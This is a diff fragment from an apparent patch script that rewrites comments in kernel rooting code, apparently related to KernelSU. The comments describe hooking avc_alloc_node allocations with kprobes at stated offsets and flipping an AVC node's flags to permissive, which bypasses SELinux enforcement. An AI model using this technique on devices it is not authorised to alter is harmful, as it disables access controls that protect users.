+        " *    denied write allocates a 96-byte struct avc_node; kprobes verify\n"
+        " *    the tclass=1/requested=128 decision and correlate the node returned\n"
+        " *    by avc_alloc_node inside avc_insert, while kmem_cache_alloc low21\n"
+        " *    0xc44e0 identifies that raw allocation.  The switch word at\n"
+        " *    node+0x1c sets AVD_FLAGS_PERMISSIVE (ae.avd.flags bit 0),\n"
+    )
+    if text.count(_comment_old) != 1:
+        die("top AVC comment anchor count=%d" % text.count(_comment_old))
+    text = text.replace(_comment_old, _comment_new)
+
+    _tr_comment_old = (
+        "/* avc_alloc_node's kmem_cache_alloc returns at ...88aca00, so the\n"
+        " * call-site low21 is 0xaca00.  A hit gives the freshly allocated\n"
+        " * avc_node whose avd.allowed can then be patched. */\n"
+    )
+    _tr_comment_new = (
+        "/* avc_alloc_node's kmem_cache_alloc call returns at ...88c44e0, so\n"
+        " * the call-site low21 is 0xc44e0.  A hit gives the freshly allocated\n"
+        " * avc_node whose ae.avd.flags byte is patched at node+0x1c. */\n"
+    )
+    if text.count(_tr_comment_old) != 1:
+        die("trace AVC comment anchor count=%d" %
+            text.count(_tr_comment_old))
+    text = text.replace(_tr_comment_old, _tr_comment_new)
+
     open(path, "w").write(text)
 
     # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
